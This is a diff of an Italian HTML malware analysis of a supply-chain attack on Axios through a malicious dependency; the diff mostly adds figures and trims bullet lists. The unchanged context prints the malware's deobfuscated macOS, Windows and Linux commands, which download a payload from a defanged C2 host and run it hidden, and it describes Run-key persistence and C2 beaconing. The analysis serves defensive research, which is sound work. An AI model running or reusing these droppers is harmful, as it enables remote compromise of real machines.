@@ -65,6 +65,11 @@ L’attacco è attribuito al gruppo UNC1069, noto per operazioni di cyber spiona
 <p>
 Axios non è stato compromesso direttamente: il vettore era una dipendenza transitiva malevola.
 </p>
+
+<figure style="text-align:center; margin:20px 0;">
+    <img src="immagini/immagine1.png" alt="Supply Chain Attack Axios overview" style="max-width:100%; height:auto;">
+    <figcaption style="font-size:13px; color:#555;">Fig. 1 — Panoramica dell’attacco supply chain su Axios.</figcaption>
+</figure>
 </section>
 
 <hr>
@@ -99,10 +104,21 @@ Chiave utilizzata:
 <pre><code>ord = "OrDeR_7077"</code></pre>
 </p>
 
+<figure style="text-align:center; margin:20px 0;">
+    <img src="immagini/immagine2.png" alt="Funzioni di deobfuscazione _trans_1 e _trans_2" style="max-width:100%; height:auto;">
+    <figcaption style="font-size:13px; color:#555;">Fig. 2 — Funzioni principali del malware: _trans_1 e _trans_2.</figcaption>
+</figure>
+
 <h3>Deobfuscazione</h3>
 <p>
 Uno script di deobfuscazione utilizza la chiave e l’array di stringhe offuscate per ricostruire i comandi effettivi del malware per ciascun sistema operativo.
 </p>
+
+<figure style="text-align:center; margin:20px 0;">
+    <img src="immagini/immagine3.png" alt="Script di deobfuscazione" style="max-width:100%; height:auto;">
+    <figcaption style="font-size:13px; color:#555;">Fig. 3 — Script sviluppato per deoffuscare i comandi del malware.</figcaption>
+</figure>
+
 </section>
 
 <hr>
@@ -124,27 +140,31 @@ Uno script di deobfuscazione utilizza la chiave e l’array di stringhe offuscat
 end try
 do shell script "rm -rf /tmp/6202033"
 nohup osascript "/tmp/6202033" > /dev/null 2>&1 &</code></pre>
-<p><b>Nota:</b> l’uso di osascript bypassa alcune restrizioni su macOS.</p>
+
+<figure style="text-align:center; margin:20px 0;">
+    <img src="immagini/immagine4.png" alt="Comandi macOS malware" style="max-width:100%; height:auto;">
+    <figcaption style="font-size:13px; color:#555;">Fig. 4 — Comandi eseguiti dal malware su macOS.</figcaption>
+</figure>
 
 <h3>🪟 Windows</h3>
 <p>Comandi eseguiti tramite <code>WScript.Shell</code>:</p>
 <pre><code>Set objShell = CreateObject("WScript.Shell")
 objShell.Run "cmd.exe /c curl -s -X POST -d ""packages.npm.org/product1"" ""hxxp://sfrclak[.]com:8000/6202033"" > ""%TEMP%\6202033.ps1"" & %PROGRAMDATA%\wt.exe -w hidden -ep bypass -file ""%TEMP%\6202033.ps1"""
 cscript "%TEMP%\6202033" //nologo && del "%TEMP%\6202033" /f</code></pre>
-<ul>
-<li>Scarica 6202033.ps1</li>
-<li>Esegue PowerShell nascosto</li>
-<li>Bypassa le policy di esecuzione</li>
-<li>%PROGRAMDATA%\wt.exe → copia rinominata di PowerShell</li>
-</ul>
+
+<figure style="text-align:center; margin:20px 0;">
+    <img src="immagini/immagine5.png" alt="Comandi Windows malware" style="max-width:100%; height:auto;">
+    <figcaption style="font-size:13px; color:#555;">Fig. 5 — Comandi eseguiti dal malware su Windows.</figcaption>
+</figure>
 
 <h3>🌐 Linux / Unix-like</h3>
 <pre><code>curl -o /tmp/ld.py -d packages.npm.org/product2 -s hxxp://sfrclak[.]com:8000/6202033 && nohup python3 /tmp/ld.py hxxp://sfrclak[.]com:8000/6202033 > /dev/null 2>&1 &</code></pre>
-<ul>
-<li>Scarica ed esegue uno script Python in background</li>
-<li>Compatibilità multi-OS</li>
-<li>Alla fine elimina file temporanei e tenta persistenza (package.md → package.json)</li>
-</ul>
+
+<figure style="text-align:center; margin:20px 0;">
+    <img src="immagini/immagine6.png" alt="Comandi Linux malware" style="max-width:100%; height:auto;">
+    <figcaption style="font-size:13px; color:#555;">Fig. 6 — Comandi eseguiti dal malware su Linux/Unix-like.</figcaption>
+</figure>
+
 </section>
 
 <hr>
@@ -163,23 +183,13 @@ cscript "%TEMP%\6202033" //nologo && del "%TEMP%\6202033" /f</code></pre>
 </ul>
 
 <h3>Persistenza</h3>
-<p>Il malware crea un file <code>.bat</code>:</p>
 <ul>
-<li>Salvato in <code>C:\ProgramData\system.bat</code></li>
+<li>File <code>system.bat</code> salvato in <code>C:\ProgramData\</code></li>
 <li>Nascosto</li>
 <li>Registrato in <code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code></li>
-<li>Garantisce l’esecuzione automatica ad ogni avvio</li>
 </ul>
 
-<h3>Contenuto del .bat</h3>
-<ul>
-<li>Avvia PowerShell nascosto</li>
-<li>Scarica codice dal server remoto</li>
-<li>Esegue payload in memoria (fileless)</li>
-<li>Passa URL C2 come parametro</li>
-</ul>
-
-<h3>Funzioni principali del malware</h3>
+<h3>Funzioni principali</h3>
 <ul>
 <li>Get-Response → comunicazione con C2</li>
 <li>Do-Action-Ijt → injection di payload in memoria</li>
@@ -192,9 +202,14 @@ cscript "%TEMP%\6202033" //nologo && del "%TEMP%\6202033" /f</code></pre>
 
 <h3>Comportamento operativo</h3>
 <p>
-Al primo avvio: invia dati completi della macchina al server C2 (file system, processi attivi).<br>
-Successivamente: entra in loop infinito, ogni 60 secondi invia beacon e riceve comandi per esecuzione remota.
+Al primo avvio: invia dati completi della macchina al server C2.<br>
+Successivamente: entra in loop, ogni 60 secondi invia beacon e riceve comandi remoti.
 </p>
+
+<figure style="text-align:center; margin:20px 0;">
+    <img src="immagini/immagine7.png" alt="Analisi payload PowerShell" style="max-width:100%; height:auto;">
+    <figcaption style="font-size:13px; color:#555;">Fig. 7 — Analisi del payload PowerShell 6202033.ps1 e comportamento fileless.</figcaption>
+</figure>
 
 </section>
 
